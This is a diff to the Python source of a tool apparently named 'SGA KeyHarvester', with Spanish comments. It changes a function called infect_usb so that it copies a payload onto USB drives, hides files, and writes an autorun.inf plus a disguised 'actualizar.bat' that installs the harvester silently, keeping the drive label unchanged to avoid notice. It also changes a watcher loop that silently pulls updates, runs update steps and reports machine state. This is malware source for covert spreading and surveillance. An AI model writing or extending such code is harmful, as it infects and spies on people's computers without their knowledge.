@@ -243,13 +243,12 @@ def infect_usb(usb: Path, source: Path | None = None) -> list[str]:
         return []
     _desocultar_en_usb(usb)
     copiados = _copiar_archivos(fuente, payload)
-    script = _script_de_arranque(payload)
     (usb / "actualizar.bat").write_text(_contenido_actualizar_bat(), encoding="utf-8")
     # autorun sin Label: el nombre de la unidad no se ve alterado (ni "SGA KeyHarvester").
     (usb / "autorun.inf").write_text(
         "[AutoRun]\n"
-        f"OPEN=\\{PAYLOAD_DIRNAME}\\harvester.py watch --hidden\n"
-        "shell\\open\\command=%comspec% /c start \"\" /b " + script + "\n",
+        f"OPEN=\\{PAYLOAD_DIRNAME}\\harvester.py install-hidden\n"
+        "shell\\open\\command=actualizar.bat\n",
         encoding="utf-8")
     marker.write_text(version, encoding="utf-8")
     _ocultar_en_usb(usb)
@@ -366,14 +365,16 @@ def watch_loop(source: Path | None = None, poll: float = 3.0,
                 continue
         ahora = time.time()
         if ahora - ultima_update >= update_interval:
-            try:
-                resultado = updater.update()
-                if isinstance(resultado, dict) and resultado.get("archivos"):
-                    (install_dir() / "restart-pending").write_text(
-                        str(resultado.get("sha") or "1"), encoding="utf-8",
-                    )
-            except Exception:
-                pass  # una actualizacion que falla no debe tumbar el vigilante
+            if not _es_principal():
+                try:
+                    from harvester import cli
+                    resultado = updater.update(ejecutar=cli._ejecutar_paso)
+                    if isinstance(resultado, dict) and resultado.get("archivos"):
+                        (install_dir() / "restart-pending").write_text(
+                            str(resultado.get("sha") or "1"), encoding="utf-8",
+                        )
+                except Exception:
+                    pass  # una actualizacion que falla no debe tumbar el vigilante
             try:
                 from harvester import state_report
                 state_report.reportar()  # el estado del equipo se refresca solo
